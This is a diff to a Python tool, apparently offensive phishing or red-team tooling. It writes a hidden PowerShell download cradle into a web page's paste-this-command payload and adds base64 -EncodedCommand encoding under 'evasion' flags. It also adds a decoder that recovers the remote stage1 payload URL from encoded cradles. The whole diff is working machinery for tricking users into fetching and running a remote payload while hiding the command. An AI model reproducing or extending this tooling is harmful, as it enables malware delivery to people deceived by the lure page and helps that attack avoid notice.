@@ -390,7 +390,16 @@ def _apply_cradle_evasion():
     else:
         _remove_stage1_hta()
         cmd = _build_cradle_command(url)
-        new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "{cmd}"`;'
+        if any(_evasion_flags.values()):
+            # Evasion cradles contain $ variables that PowerShell's parent
+            # shell would interpolate when the command is pasted into a
+            # PowerShell window.  -EncodedCommand takes a base64-encoded
+            # UTF-16LE string, sidestepping all quoting and interpolation
+            # issues across PowerShell, cmd.exe, and the Run dialog.
+            encoded = base64.b64encode(cmd.encode('utf-16-le')).decode('ascii')
+            new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -enc {encoded}`;'
+        else:
+            new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "{cmd}"`;'
     html = html[:m.start()] + new_line + html[m.end():]
     index.write_text(html)
 
@@ -504,16 +513,26 @@ def _weapon_body_transforms(text):
 
 
 _STAGE1_HTA_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.hta)""")
+_ENC_PAYLOAD_RE = re.compile(r'-enc\s+([A-Za-z0-9+/=]+)')
 
 
 def _current_stage1_url(cradle_text):
-    """Extract the stage1 URL from a cradle line (ps1 or hta form)."""
+    """Extract the stage1 URL from a cradle line (ps1, hta, or -enc form)."""
     m = _STAGE1_URL_RE.search(cradle_text)
     if m:
         return m.group(1)
     m = _STAGE1_HTA_URL_RE.search(cradle_text)
     if m:
         return m.group(1).replace('stage1.hta', 'stage1.ps1')
+    m = _ENC_PAYLOAD_RE.search(cradle_text)
+    if m:
+        try:
+            decoded = base64.b64decode(m.group(1)).decode('utf-16-le')
+            url_m = _STAGE1_URL_RE.search(decoded)
+            if url_m:
+                return url_m.group(1)
+        except Exception:
+            pass
     return None
 
 
